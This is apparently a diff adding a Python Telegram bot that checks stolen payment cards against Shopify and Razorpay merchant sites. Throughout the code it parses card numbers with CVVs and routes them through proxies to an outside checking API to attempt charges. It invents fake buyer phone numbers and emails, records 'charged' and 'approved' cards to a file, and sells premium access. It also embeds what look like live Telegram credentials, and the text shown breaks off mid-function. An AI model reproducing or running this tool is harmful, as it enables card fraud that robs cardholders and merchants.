@@ -1,0 +1,1230 @@
+# razorpay_shopify_bot.py
+import asyncio
+import aiohttp
+import aiofiles
+import json
+import os
+import re
+import random
+import string
+import time
+import hashlib
+import datetime
+from telethon import TelegramClient, events, Button
+from telethon.tl.types import KeyboardButtonCallback
+from urllib.parse import urlparse
+
+# ==================== CONFIGURATION ====================
+API_ID = 21124241
+API_HASH = "b7ddce3d3683f54eae73fa468"
+BOT_TOKEN = "8894769120:AAEmQLRCAQWM6nTcJbzi3_Vf3AmLmFeljb8"  # New Bot Token
+OWNER_ID = 7205267248  # Owner ID
+OWNER_NAME = "@Cvvvwasi"  # Owner Name
+ADMIN_ID = [7205267248]  # Admin IDs (Owner)
+
+GROUP_ID = --1003718418094  # Replace with your Group ID
+
+# Files
+PREMIUM_FILE = "premium.json"
+SITE_FILE = "user_sites.json"
+KEYS_FILE = "keys.json"
+CC_FILE = "cc.txt"
+BANNED_FILE = "banned_users.json"
+PROXY_FILE = "proxy.json"
+RAZORPAY_SITES_FILE = "razorpay_sites.txt"
+SHOPIFY_SITES_FILE = "shopify_sites.txt"
+
+# Razorpay Configuration
+RAZORPAY_BUILD = "9cb57fdf457e44eac4384e182f925070ff5488d9"
+RAZORPAY_BUILD_V1 = "715e3c0a534a4e4fa59a19e1d2a3cc3daf1837e2"
+RAZORPAY_DEFAULT_URLS = [
+    "https://pages.razorpay.com/lckuk-international",
+]
+
+ACTIVE_PROCESSES = {}
+TEMP_WORKING_SITES = {}
+
+# ==================== UTILITY FUNCTIONS ====================
+
+async def create_json_file(filename):
+    try:
+        if not os.path.exists(filename):
+            async with aiofiles.open(filename, "w") as file:
+                await file.write(json.dumps({}))
+    except Exception as e:
+        print(f"Error creating {filename}: {str(e)}")
+
+async def initialize_files():
+    for file in [PREMIUM_FILE, SITE_FILE, KEYS_FILE, BANNED_FILE, PROXY_FILE]:
+        await create_json_file(file)
+    
+    # Create text files if they don't exist
+    for txt_file in [RAZORPAY_SITES_FILE, SHOPIFY_SITES_FILE]:
+        if not os.path.exists(txt_file):
+            async with aiofiles.open(txt_file, "w") as f:
+                await f.write("")
+
+async def load_json(filename):
+    try:
+        if not os.path.exists(filename):
+            await create_json_file(filename)
+        async with aiofiles.open(filename, "r") as f:
+            content = await f.read()
+            return json.loads(content) if content else {}
+    except Exception as e:
+        print(f"Error loading {filename}: {str(e)}")
+        return {}
+
+async def save_json(filename, data):
+    try:
+        async with aiofiles.open(filename, "w") as f:
+            await f.write(json.dumps(data, indent=4))
+    except Exception as e:
+        print(f"Error saving {filename}: {str(e)}")
+
+def generate_key():
+    return ''.join(random.choices(string.ascii_uppercase + string.digits, k=12))
+
+async def is_premium_user(user_id):
+    premium_users = await load_json(PREMIUM_FILE)
+    user_data = premium_users.get(str(user_id))
+    if not user_data:
+        return False
+    expiry_date = datetime.datetime.fromisoformat(user_data['expiry'])
+    current_date = datetime.datetime.now()
+    if current_date > expiry_date:
+        del premium_users[str(user_id)]
+        await save_json(PREMIUM_FILE, premium_users)
+        return False
+    return True
+
+async def add_premium_user(user_id, days):
+    premium_users = await load_json(PREMIUM_FILE)
+    expiry_date = datetime.datetime.now() + datetime.timedelta(days=days)
+    premium_users[str(user_id)] = {
+        'expiry': expiry_date.isoformat(),
+        'added_by': OWNER_NAME,
+        'days': days
+    }
+    await save_json(PREMIUM_FILE, premium_users)
+
+async def remove_premium_user(user_id):
+    premium_users = await load_json(PREMIUM_FILE)
+    if str(user_id) in premium_users:
+        del premium_users[str(user_id)]
+        await save_json(PREMIUM_FILE, premium_users)
+        return True
+    return False
+
+async def is_banned_user(user_id):
+    banned_users = await load_json(BANNED_FILE)
+    return str(user_id) in banned_users
+
+async def ban_user(user_id, banned_by):
+    banned_users = await load_json(BANNED_FILE)
+    banned_users[str(user_id)] = {
+        'banned_at': datetime.datetime.now().isoformat(),
+        'banned_by': banned_by
+    }
+    await save_json(BANNED_FILE, banned_users)
+
+async def unban_user(user_id):
+    banned_users = await load_json(BANNED_FILE)
+    if str(user_id) in banned_users:
+        del banned_users[str(user_id)]
+        await save_json(BANNED_FILE, banned_users)
+        return True
+    return False
+
+async def get_bin_info(card_number):
+    try:
+        bin_number = card_number[:6]
+        timeout = aiohttp.ClientTimeout(total=10)
+        async with aiohttp.ClientSession(timeout=timeout) as session:
+            async with session.get(f"https://bins.antipublic.cc/bins/{bin_number}") as res:
+                if res.status != 200:
+                    return "-", "-", "-", "-", "-", "🏳️"
+                response_text = await res.text()
+                try:
+                    data = json.loads(response_text)
+                    brand = data.get('brand', '-')
+                    bin_type = data.get('type', '-')
+                    level = data.get('level', '-')
+                    bank = data.get('bank', '-')
+                    country = data.get('country_name', '-')
+                    flag = data.get('country_flag', '🏳️')
+                    return brand, bin_type, level, bank, country, flag
+                except json.JSONDecodeError:
+                    return "-", "-", "-", "-", "-", "🏳️"
+    except Exception:
+        return "-", "-", "-", "-", "-", "🏳️"
+
+def normalize_card(text):
+    if not text:
+        return None
+    text = text.replace('\n', ' ').replace('/', ' ')
+    numbers = re.findall(r'\d+', text)
+    cc = mm = yy = cvv = ''
+    for part in numbers:
+        if len(part) == 16:
+            cc = part
+        elif len(part) == 4 and part.startswith('20'):
+            yy = part[2:]
+        elif len(part) == 2 and int(part) <= 12 and mm == '':
+            mm = part
+        elif len(part) == 2 and not part.startswith('20') and yy == '':
+            yy = part
+        elif len(part) in [3, 4] and cvv == '':
+            cvv = part
+    if cc and mm and yy and cvv:
+        return f"{cc}|{mm}|{yy}|{cvv}"
+    return None
+
+def extract_card(text):
+    match = re.search(r'(\d{12,16})[|\s/]*(\d{1,2})[|\s/]*(\d{2,4})[|\s/]*(\d{3,4})', text)
+    if match:
+        cc, mm, yy, cvv = match.groups()
+        if len(yy) == 4:
+            yy = yy[2:]
+        return f"{cc}|{mm}|{yy}|{cvv}"
+    return normalize_card(text)
+
+def extract_all_cards(text):
+    cards = set()
+    for line in text.splitlines():
+        card = extract_card(line)
+        if card:
+            cards.add(card)
+    return list(cards)
+
+def is_valid_url_or_domain(url):
+    domain = url.lower()
+    if domain.startswith(('http://', 'https://')):
+        try:
+            parsed = urlparse(url)
+        except:
+            return False
+        domain = parsed.netloc
+    domain_pattern = r'^[a-zA-Z0-9]([a-zA-Z0-9\-]*[a-zA-Z0-9])?(\.[a-zA-Z0-9]([a-zA-Z0-9\-]*[a-zA-Z0-9])?)*\.[a-zA-Z]{2,}$'
+    return bool(re.match(domain_pattern, domain))
+
+def extract_urls_from_text(text):
+    clean_urls = set()
+    lines = text.split('\n')
+    for line in lines:
+        cleaned_line = re.sub(r'^[\s\-\+\|,\d\.\)\(\[\]]+', '', line.strip()).split(' ')[0]
+        if cleaned_line and is_valid_url_or_domain(cleaned_line):
+            clean_urls.add(cleaned_line)
+    return list(clean_urls)
+
+async def get_user_proxy(user_id):
+    proxies = await load_json(PROXY_FILE)
+    user_proxies = proxies.get(str(user_id), [])
+    if not user_proxies:
+        return None
+    return random.choice(user_proxies)
+
+def parse_proxy_format(proxy):
+    import re
+    proxy = proxy.strip()
+    proxy_type = 'http'
+    
+    protocol_match = re.match(r'^(socks5|socks4|http|https)://(.+)$', proxy, re.IGNORECASE)
+    if protocol_match:
+        proxy_type = protocol_match.group(1).lower()
+        proxy = protocol_match.group(2)
+    
+    host = ''
+    port = ''
+    username = ''
+    password = ''
+    
+    match = re.match(r'^([^@:]+):([^@]+)@([^:@]+):(\d+)$', proxy)
+    if match:
+        username, password, host, port = match.groups()
+    elif re.match(r'^([^:@]+):(\d+)$', proxy):
+        match = re.match(r'^([^:@]+):(\d+)$', proxy)
+        host, port = match.groups()
+    else:
+        match = re.match(r'^([^:]+):(\d+):([^:]+):(.+)$', proxy)
+        if match:
+            potential_host, potential_port, potential_user, potential_pass = match.groups()
+            if 0 < int(potential_port) <= 65535:
+                host, port, username, password = potential_host, potential_port, potential_user, potential_pass
+    
+    if not host or not port:
+        return None
+    
+    try:
+        port_num = int(port)
+        if port_num <= 0 or port_num > 65535:
+            return None
+    except ValueError:
+        return None
+    
+    if username and password:
+        if proxy_type in ['socks5', 'socks4']:
+            proxy_url = f'{proxy_type}://{username}:{password}@{host}:{port}'
+        else:
+            proxy_url = f'http://{username}:{password}@{host}:{port}'
+    else:
+        if proxy_type in ['socks5', 'socks4']:
+            proxy_url = f'{proxy_type}://{host}:{port}'
+        else:
+            proxy_url = f'http://{host}:{port}'
+    
+    return {
+        'ip': host,
+        'port': port,
+        'username': username if username else None,
+        'password': password if password else None,
+        'proxy_url': proxy_url,
+        'type': proxy_type
+    }
+
+async def test_proxy(proxy_url):
+    try:
+        timeout = aiohttp.ClientTimeout(total=15)
+        async with aiohttp.ClientSession(timeout=timeout) as session:
+            async with session.get('http://api.ipify.org?format=json', proxy=proxy_url) as res:
+                if res.status == 200:
+                    data = await res.json()
+                    return True, data.get('ip', 'Unknown')
+                return False, None
+    except Exception as e:
+        return False, str(e)
+
+async def save_approved_card(card, status, response, gateway, price):
+    try:
+        async with aiofiles.open(CC_FILE, "a", encoding="utf-8") as f:
+            await f.write(f"{card} | {status} | {response} | {gateway} | {price}\n")
+    except Exception as e:
+        print(f"Error saving card: {str(e)}")
+
+async def pin_charged_message(event, message):
+    try:
+        if event.is_group:
+            await message.pin()
+    except Exception as e:
+        print(f"Failed to pin message: {e}")
+
+def get_cc_limit(access_type, user_id=None):
+    if user_id and user_id == OWNER_ID:
+        return 9999
+    if "premium" in access_type:
+        return 500
+    return 50
+
+async def can_use(user_id, chat):
+    if await is_banned_user(user_id):
+        return False, "banned"
+    
+    is_premium = await is_premium_user(user_id)
+    is_private = chat.id == user_id
+    
+    if is_private:
+        if is_premium or user_id == OWNER_ID:
+            return True, "premium_private"
+        else:
+            return False, "no_access"
+    else:
+        if is_premium or user_id == OWNER_ID:
+            return True, "premium_group"
+        else:
+            return True, "group_free"
+
+def banned_user_message():
+    return "🚫 **You Are Banned!**\n\nYou are not allowed to use this bot."
+
+# ==================== SHOPIFY CHECKER ====================
+
+async def check_shopify_card(card, site, user_id=None):
+    proxy_data = await get_user_proxy(user_id) if user_id else None
+    
+    try:
+        if not site.startswith('http'):
+            site = f'https://{site}'
+        
+        proxy_str = None
+        if proxy_data:
+            ip = proxy_data.get('ip')
+            port = proxy_data.get('port')
+            username = proxy_data.get('username')
+            password = proxy_data.get('password')
+            if username and password:
+                proxy_str = f"{ip}:{port}:{username}:{password}"
+            else:
+                proxy_str = f"{ip}:{port}"
+        
+        url = f'https://teamoicxkiller.online/code/index.php?cc={card}&url={site}'
+        if proxy_str:
+            url += f'&proxy={proxy_str}'
+        
+        timeout = aiohttp.ClientTimeout(total=100)
+        async with aiohttp.ClientSession(timeout=timeout) as session:
+            async with session.get(url) as res:
+                if res.status != 200:
+                    return {"Response": f"HTTP_ERROR_{res.status}", "Price": "-", "Gateway": "-"}
+                
+                try:
+                    response_json = await res.json()
+                except:
+                    response_text = await res.text()
+                    return {"Response": f"Invalid JSON: {response_text[:100]}", "Price": "-", "Gateway": "-"}
+                
+                api_response = response_json.get('Response', '')
+                price = response_json.get('Price', '-')
+                if price != '-':
+                    price = f"${price}"
+                gateway = response_json.get('Gate', 'Shopify')
+                
+                if "Order completed" in api_response or "💎" in api_response:
+                    return {"Response": api_response, "Price": price, "Gateway": gateway, "Status": "Charged"}
+                elif any(key in api_response.lower() for key in ["invalid_cvv", "incorrect_cvv", "insufficient_funds", "approved", "success"]):
+                    return {"Response": api_response, "Price": price, "Gateway": gateway, "Status": "Approved"}
+                else:
+                    return {"Response": api_response, "Price": price, "Gateway": gateway, "Status": api_response}
+    except Exception as e:
+        return {"Response": str(e), "Price": "-", "Gateway": "-"}
+
+def is_site_dead(response_text):
+    if not response_text:
+        return True
+    response_lower = response_text.lower()
+    dead_indicators = [
+        'invalid url', 'error in 1st req', 'cloudflare', 'connection failed',
+        'timed out', 'access denied', 'could not resolve', 'timeout',
+        '502', '503', '504', 'bad gateway', 'service unavailable'
+    ]
+    return any(indicator in response_lower for indicator in dead_indicators)
+
+async def load_shopify_sites():
+    if not os.path.exists(SHOPIFY_SITES_FILE):
+        return []
+    async with aiofiles.open(SHOPIFY_SITES_FILE, "r") as f:
+        content = await f.read()
+        return [line.strip() for line in content.splitlines() if line.strip()]
+
+async def load_razorpay_sites():
+    if not os.path.exists(RAZORPAY_SITES_FILE):
+        return RAZORPAY_DEFAULT_URLS.copy()
+    async with aiofiles.open(RAZORPAY_SITES_FILE, "r") as f:
+        content = await f.read()
+        sites = [line.strip() for line in content.splitlines() if line.strip()]
+        return sites if sites else RAZORPAY_DEFAULT_URLS.copy()
+
+# ==================== RAZORPAY CHECKER ====================
+
+def generate_rzp_device_id():
+    random_bytes = os.urandom(16)
+    fhash = hashlib.sha1(random_bytes).hexdigest()
+    ts = str(int(time.time() * 1000))
+    rnd = f"{random.randint(0, 99999999):08d}"
+    return f"1.{fhash}.{ts}.{rnd}", fhash
+
+def generate_rzp_session_id():
+    base62 = string.ascii_lowercase + string.ascii_uppercase + string.digits
+    return ''.join(random.choice(base62) for _ in range(14))
+
+def gen_indian_phone():
+    first = random.choice(['6', '7', '8', '9'])
+    rest = ''.join(str(random.randint(0, 9)) for _ in range(9))
+    return f"+91{first}{rest}"
+
+def gen_email():
+    names = ['alex', 'john', 'mike', 'sara', 'david', 'emma', 'james', 'lisa', 'chris', 'anna']
+    return f"{random.choice(names)}{random.randint(100, 9999)}@gmail.com"
+
+def get_brand(cc):
+    if cc.startswith('4'):
+        return "visa"
+    if len(cc) >= 2:
+        if cc[:2] in ['51', '52', '53', '54', '55']:
+            return "mastercard"
+        if cc[:2] in ['34', '37']:
+            return "amex"
+    if cc.startswith('6011') or cc.startswith('65'):
+        return "discover"
+    return "unknown"
+
+def find_between(content, start, end):
+    si = content.find(start)
+    if si == -1:
+        return ""
+    si += len(start)
+    ei = content.find(end, si)
+    if ei == -1:
+        return ""
+    return content[si:ei]
+
+def extract_json_var(content, var_name):
+    prefix = f"var {var_name} ="
+    start_idx = content.find(prefix)
+    if start_idx == -1:
+        return ""
+    start_idx += len(prefix)
+    while start_idx < len(content) and content[start_idx] in ' \t\n\r':
+        start_idx += 1
+    if start_idx >= len(content) or content[start_idx] != '{':
+        return ""
+    depth = 0
+    in_string = False
+    escaped = False
+    for i in range(start_idx, len(content)):
+        c = content[i]
+        if escaped:
+            escaped = False
+            continue
+        if c == '\\' and in_string:
+            escaped = True
+            continue
+        if c == '"':
+            in_string = not in_string
+            continue
+        if in_string:
+            continue
+        if c == '{':
+            depth += 1
+        elif c == '}':
+            depth -= 1
+            if depth == 0:
+                return content[start_idx:i+1]
+    return ""
+
+async def check_razorpay_card(card, site, user_id=None):
+    proxy_data = await get_user_proxy(user_id) if user_id else None
+    
+    try:
+        parts = card.split('|')
+        if len(parts) != 4:
+            return {"Response": "Invalid card format", "Price": "-", "Gateway": "Razorpay"}
+        
+        cc, mm, yy, cvv = parts
+        if len(yy) == 4:
+            yy = yy[2:]
+        
+        year = int(f"20{yy}")
+        brand = get_brand(cc)
+        phone = gen_indian_phone()
+        phone_short = phone[3:]
+        email = gen_email()
+        
+        rzp_device_id, fhash = generate_rzp_device_id()
+        rzp_session_id = generate_rzp_session_id()
+        
+        proxy_str = None
+        if proxy_data:
+            ip = proxy_data.get('ip')
+            port = proxy_data.get('port')
+            username = proxy_data.get('username')
+            password = proxy_data.get('password')
+            if username and password:
+                proxy_str = f"{ip}:{port}:{username}:{password}"
+            else:
+                proxy_str = f"{ip}:{port}"
+        
+        api_url = f'https://teamoicxkiller.online/code/razorpay.php?cc={card}&url={site}&type=razorpay'
+        if proxy_str:
+            api_url += f'&proxy={proxy_str}'
+        
+        timeout = aiohttp.ClientTimeout(total=120)
+        async with aiohttp.ClientSession(timeout=timeout) as session:
+            async with session.get(api_url) as res:
+                if res.status != 200:
+                    return {"Response": f"HTTP_ERROR_{res.status}", "Price": "-", "Gateway": "Razorpay"}
+                
+                try:
+                    response_json = await res.json()
+                except:
+                    response_text = await res.text()
+                    return {"Response": f"Invalid JSON: {response_text[:100]}", "Price": "-", "Gateway": "Razorpay"}
+                
+                api_response = response_json.get('Response', '')
+                price = response_json.get('Price', '-')
+                if price != '-':
+                    price = f"${price}"
+                
+                if "charged" in api_response.lower() or "order completed" in api_response.lower():
+                    return {"Response": api_response, "Price": price, "Gateway": "Razorpay", "Status": "Charged"}
+                elif "approved" in api_response.lower() or "insufficient" in api_response.lower():
+                    return {"Response": api_response, "Price": price, "Gateway": "Razorpay", "Status": "Approved"}
+                else:
+                    return {"Response": api_response, "Price": price, "Gateway": "Razorpay", "Status": api_response}
+    except Exception as e:
+        return {"Response": str(e), "Price": "-", "Gateway": "Razorpay"}
+
+# ==================== TELEGRAM BOT ====================
+
+client = TelegramClient('cc_bot', API_ID, API_HASH)
+
+# ==================== COMMAND HANDLERS ====================
+
+@client.on(events.NewMessage(pattern=r'(?i)^[/.](start|cmds?|commands?)$'))
+async def start(event):
+    can_access, access_type = await can_use(event.sender_id, event.chat)
+    if access_type == "banned":
+        return await event.reply(banned_user_message())
+    
+    text = f"""🚀 **Razorpay + Shopify Card Checker Bot**
+
+**Shopify Commands:**
+`/sh` ⇾ Check single card on Shopify
+`/msh` ⇾ Check multiple cards
+`/mtxt` ⇾ Check cards from .txt file
+`/add` <site> ⇾ Add Shopify site
+`/rm` <site> ⇾ Remove Shopify site
+
+**Razorpay Commands:**
+`/rz` ⇾ Check single card on Razorpay
+`/mrz` ⇾ Check multiple cards on Razorpay
+`/rztxt` ⇾ Check cards from .txt on Razorpay
+`/addrz` <site> ⇾ Add Razorpay site
+`/rmrz` <site> ⇾ Remove Razorpay site
+
+**Bot Management:**
+`/redeem` <key> ⇾ Redeem premium key
+`/credits` ⇾ Check your credits
+`/info` ⇾ Your user info
+`/addpxy` <proxy> ⇾ Add proxy
+`/proxy` ⇾ View proxies
+`/rmpxy` <index> ⇾ Remove proxy
+
+👑 **Owner:** {OWNER_NAME}
+"""
+    
+    await event.reply(text)
+
+# ==================== SHOPIFY COMMANDS ====================
+
+@client.on(events.NewMessage(pattern='/add'))
+async def add_site(event):
+    can_access, access_type = await can_use(event.sender_id, event.chat)
+    if access_type == "banned":
+        return await event.reply(banned_user_message())
+    
+    try:
+        add_text = event.raw_text[4:].strip()
+        if not add_text:
+            return await event.reply("Format: /add site.com")
+        
+        sites_to_add = extract_urls_from_text(add_text)
+        if not sites_to_add:
+            return await event.reply("No valid URLs found!")
+        
+        if not os.path.exists(SHOPIFY_SITES_FILE):
+            async with aiofiles.open(SHOPIFY_SITES_FILE, "w") as f:
+                await f.write("")
+        
+        async with aiofiles.open(SHOPIFY_SITES_FILE, "r") as f:
+            content = await f.read()
+            existing_sites = set(line.strip() for line in content.splitlines() if line.strip())
+        
+        added_sites = []
+        for site in sites_to_add:
+            if site not in existing_sites:
+                existing_sites.add(site)
+                added_sites.append(site)
+        
+        async with aiofiles.open(SHOPIFY_SITES_FILE, "w") as f:
+            await f.write("\n".join(existing_sites))
+        
+        if added_sites:
+            await event.reply(f"✅ Added {len(added_sites)} Shopify site(s):\n" + "\n".join(added_sites))
+        else:
+            await event.reply("No new sites to add.")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/rm'))
+async def remove_site(event):
+    can_access, access_type = await can_use(event.sender_id, event.chat)
+    if access_type == "banned":
+        return await event.reply(banned_user_message())
+    
+    try:
+        rm_text = event.raw_text[3:].strip()
+        if not rm_text:
+            return await event.reply("Format: /rm site.com")
+        
+        sites_to_remove = extract_urls_from_text(rm_text)
+        if not sites_to_remove:
+            return await event.reply("No valid URLs found!")
+        
+        if not os.path.exists(SHOPIFY_SITES_FILE):
+            return await event.reply("No sites found!")
+        
+        async with aiofiles.open(SHOPIFY_SITES_FILE, "r") as f:
+            content = await f.read()
+            existing_sites = set(line.strip() for line in content.splitlines() if line.strip())
+        
+        removed_sites = []
+        for site in sites_to_remove:
+            if site in existing_sites:
+                existing_sites.remove(site)
+                removed_sites.append(site)
+        
+        async with aiofiles.open(SHOPIFY_SITES_FILE, "w") as f:
+            await f.write("\n".join(existing_sites))
+        
+        if removed_sites:
+            await event.reply(f"✅ Removed {len(removed_sites)} Shopify site(s):\n" + "\n".join(removed_sites))
+        else:
+            await event.reply("No matching sites found.")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern=r'(?i)^[/.]sh$'))
+async def sh_command(event):
+    can_access, access_type = await can_use(event.sender_id, event.chat)
+    if access_type == "banned":
+        return await event.reply(banned_user_message())
+    
+    if not can_access and event.sender_id != OWNER_ID:
+        return await event.reply("❌ Premium access required! Use /redeem to get premium.")
+    
+    proxy_data = await get_user_proxy(event.sender_id)
+    if not proxy_data and event.sender_id != OWNER_ID:
+        return await event.reply("⚠️ Proxy Required!\nUse /addpxy ip:port:user:pass")
+    
+    card = None
+    if event.reply_to_msg_id:
+        replied_msg = await event.get_reply_message()
+        if replied_msg and replied_msg.text:
+            card = extract_card(replied_msg.text)
+        if not card:
+            return await event.reply("Couldn't extract card from replied message")
+    else:
+        card = extract_card(event.raw_text)
+        if not card:
+            return await event.reply("Format: /sh cc|mm|yy|cvv")
+    
+    sites = await load_shopify_sites()
+    if not sites:
+        return await event.reply("No Shopify sites added! Use /add to add sites.")
+    
+    loading_msg = await event.reply("🔄 Checking card...")
+    start_time = time.time()
+    
+    try:
+        selected_site = random.choice(sites)
+        result = await check_shopify_card(card, selected_site, event.sender_id)
+        
+        end_time = time.time()
+        elapsed = round(end_time - start_time, 2)
+        
+        brand, bin_type, level, bank, country, flag = await get_bin_info(card.split("|")[0])
+        
+        if "Charged" in result.get("Status", ""):
+            status_emoji = "✅ CHARGED 💎"
+            await save_approved_card(card, "CHARGED", result.get('Response'), result.get('Gateway'), result.get('Price'))
+        elif "Approved" in result.get("Status", ""):
+            status_emoji = "✅ APPROVED"
+            await save_approved_card(card, "APPROVED", result.get('Response'), result.get('Gateway'), result.get('Price'))
+        else:
+            status_emoji = "❌ DECLINED"
+        
+        msg = f"""{status_emoji}
+
+**Card:** `{card}`
+**Gateway:** {result.get('Gateway', 'Shopify')}
+**Response:** {result.get('Response', 'N/A')}
+**Price:** {result.get('Price', '-')}
+
+**BIN Info:** {brand} - {bin_type} - {level}
+**Bank:** {bank}
+**Country:** {country} {flag}
+
+**Time:** {elapsed}s
+**Checker:** {OWNER_NAME}"""
+        
+        await loading_msg.delete()
+        result_msg = await event.reply(msg)
+        
+        if "Charged" in result.get("Status", ""):
+            await pin_charged_message(event, result_msg)
+            
+    except Exception as e:
+        await loading_msg.delete()
+        await event.reply(f"Error: {e}")
+
+# ==================== RAZORPAY COMMANDS ====================
+
+@client.on(events.NewMessage(pattern='/addrz'))
+async def add_razorpay_site(event):
+    can_access, access_type = await can_use(event.sender_id, event.chat)
+    if access_type == "banned":
+        return await event.reply(banned_user_message())
+    
+    try:
+        add_text = event.raw_text[6:].strip()
+        if not add_text:
+            return await event.reply("Format: /addrz site.com")
+        
+        sites_to_add = extract_urls_from_text(add_text)
+        if not sites_to_add:
+            return await event.reply("No valid URLs found!")
+        
+        if not os.path.exists(RAZORPAY_SITES_FILE):
+            async with aiofiles.open(RAZORPAY_SITES_FILE, "w") as f:
+                await f.write("")
+        
+        async with aiofiles.open(RAZORPAY_SITES_FILE, "r") as f:
+            content = await f.read()
+            existing_sites = set(line.strip() for line in content.splitlines() if line.strip())
+        
+        added_sites = []
+        for site in sites_to_add:
+            if site not in existing_sites:
+                existing_sites.add(site)
+                added_sites.append(site)
+        
+        async with aiofiles.open(RAZORPAY_SITES_FILE, "w") as f:
+            await f.write("\n".join(existing_sites))
+        
+        if added_sites:
+            await event.reply(f"✅ Added {len(added_sites)} Razorpay site(s):\n" + "\n".join(added_sites))
+        else:
+            await event.reply("No new sites to add.")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/rmrz'))
+async def remove_razorpay_site(event):
+    can_access, access_type = await can_use(event.sender_id, event.chat)
+    if access_type == "banned":
+        return await event.reply(banned_user_message())
+    
+    try:
+        rm_text = event.raw_text[5:].strip()
+        if not rm_text:
+            return await event.reply("Format: /rmrz site.com")
+        
+        sites_to_remove = extract_urls_from_text(rm_text)
+        if not sites_to_remove:
+            return await event.reply("No valid URLs found!")
+        
+        if not os.path.exists(RAZORPAY_SITES_FILE):
+            return await event.reply("No sites found!")
+        
+        async with aiofiles.open(RAZORPAY_SITES_FILE, "r") as f:
+            content = await f.read()
+            existing_sites = set(line.strip() for line in content.splitlines() if line.strip())
+        
+        removed_sites = []
+        for site in sites_to_remove:
+            if site in existing_sites:
+                existing_sites.remove(site)
+                removed_sites.append(site)
+        
+        async with aiofiles.open(RAZORPAY_SITES_FILE, "w") as f:
+            await f.write("\n".join(existing_sites))
+        
+        if removed_sites:
+            await event.reply(f"✅ Removed {len(removed_sites)} Razorpay site(s):\n" + "\n".join(removed_sites))
+        else:
+            await event.reply("No matching sites found.")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern=r'(?i)^[/.]rz$'))
+async def rz_command(event):
+    can_access, access_type = await can_use(event.sender_id, event.chat)
+    if access_type == "banned":
+        return await event.reply(banned_user_message())
+    
+    if not can_access and event.sender_id != OWNER_ID:
+        return await event.reply("❌ Premium access required! Use /redeem to get premium.")
+    
+    proxy_data = await get_user_proxy(event.sender_id)
+    if not proxy_data and event.sender_id != OWNER_ID:
+        return await event.reply("⚠️ Proxy Required!\nUse /addpxy ip:port:user:pass")
+    
+    card = None
+    if event.reply_to_msg_id:
+        replied_msg = await event.get_reply_message()
+        if replied_msg and replied_msg.text:
+            card = extract_card(replied_msg.text)
+        if not card:
+            return await event.reply("Couldn't extract card from replied message")
+    else:
+        card = extract_card(event.raw_text)
+        if not card:
+            return await event.reply("Format: /rz cc|mm|yy|cvv")
+    
+    sites = await load_razorpay_sites()
+    if not sites:
+        return await event.reply("No Razorpay sites added! Use /addrz to add sites.")
+    
+    loading_msg = await event.reply("🔄 Checking card on Razorpay...")
+    start_time = time.time()
+    
+    try:
+        selected_site = random.choice(sites)
+        result = await check_razorpay_card(card, selected_site, event.sender_id)
+        
+        end_time = time.time()
+        elapsed = round(end_time - start_time, 2)
+        
+        brand, bin_type, level, bank, country, flag = await get_bin_info(card.split("|")[0])
+        
+        if "Charged" in result.get("Status", ""):
+            status_emoji = "✅ CHARGED 💎"
+            await save_approved_card(card, "CHARGED", result.get('Response'), result.get('Gateway'), result.get('Price'))
+        elif "Approved" in result.get("Status", ""):
+            status_emoji = "✅ APPROVED"
+            await save_approved_card(card, "APPROVED", result.get('Response'), result.get('Gateway'), result.get('Price'))
+        else:
+            status_emoji = "❌ DECLINED"
+        
+        msg = f"""{status_emoji}
+
+**Card:** `{card}`
+**Gateway:** {result.get('Gateway', 'Razorpay')}
+**Response:** {result.get('Response', 'N/A')}
+**Price:** {result.get('Price', '-')}
+
+**BIN Info:** {brand} - {bin_type} - {level}
+**Bank:** {bank}
+**Country:** {country} {flag}
+
+**Time:** {elapsed}s
+**Checker:** {OWNER_NAME}"""
+        
+        await loading_msg.delete()
+        result_msg = await event.reply(msg)
+        
+        if "Charged" in result.get("Status", ""):
+            await pin_charged_message(event, result_msg)
+            
+    except Exception as e:
+        await loading_msg.delete()
+        await event.reply(f"Error: {e}")
+
+# ==================== PROXY COMMANDS ====================
+
+@client.on(events.NewMessage(pattern='/addpxy'))
+async def add_proxy(event):
+    if event.is_group:
+        return await event.reply("🔒 This command only works in private chat!")
+    
+    if await is_banned_user(event.sender_id):
+        return await event.reply(banned_user_message())
+    
+    try:
+        parts = event.raw_text.split(maxsplit=1)
+        if len(parts) != 2:
+            return await event.reply("Format: /addpxy ip:port:username:password\nOr: /addpxy ip:port")
+        
+        proxy_str = parts[1].strip()
+        proxy_data = parse_proxy_format(proxy_str)
+        
+        if not proxy_data:
+            return await event.reply("❌ Invalid proxy format!\n\nUse: ip:port:username:password or ip:port")
+        
+        proxies = await load_json(PROXY_FILE)
+        user_proxies = proxies.get(str(event.sender_id), [])
+        
+        if len(user_proxies) >= 10:
+            return await event.reply("❌ Proxy Limit Reached!\n\nYou can only add up to 10 proxies.\nUse /rmpxy to remove old ones.")
+        
+        for existing_proxy in user_proxies:
+            if existing_proxy['proxy_url'] == proxy_data['proxy_url']:
+                return await event.reply("⚠️ This proxy is already added!")
+        
+        testing_msg = await event.reply("🔄 Testing proxy...")
+        is_working, result = await test_proxy(proxy_data['proxy_url'])
+        
+        if not is_working:
+            await testing_msg.edit(f"❌ Proxy is not working!\n\nError: {result}")
+            return
+        
+        user_proxies.append(proxy_data)
+        proxies[str(event.sender_id)] = user_proxies
+        await save_json(PROXY_FILE, proxies)
+        
+        auth_display = f"👤 {proxy_data['username']}" if proxy_data.get('username') else "🔓 No Auth"
+        await testing_msg.edit(f"✅ Proxy added successfully!\n\n🌐 External IP: {result}\n📍 Proxy: {proxy_data['ip']}:{proxy_data['port']}\n{auth_display}\n📊 Total Proxies: {len(user_proxies)}/10")
+        
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/rmpxy'))
+async def remove_proxy(event):
+    if event.is_group:
+        return await event.reply("🔒 This command only works in private chat!")
+    
+    if await is_banned_user(event.sender_id):
+        return await event.reply(banned_user_message())
+    
+    try:
+        proxies = await load_json(PROXY_FILE)
+        user_proxies = proxies.get(str(event.sender_id), [])
+        
+        if not user_proxies:
+            return await event.reply("❌ You don't have any proxy saved!")
+        
+        parts = event.raw_text.split(maxsplit=1)
+        
+        if len(parts) == 1:
+            return await event.reply("Format: /rmpxy <index>\nOr: /rmpxy all\n\nUse /proxy to see index numbers")
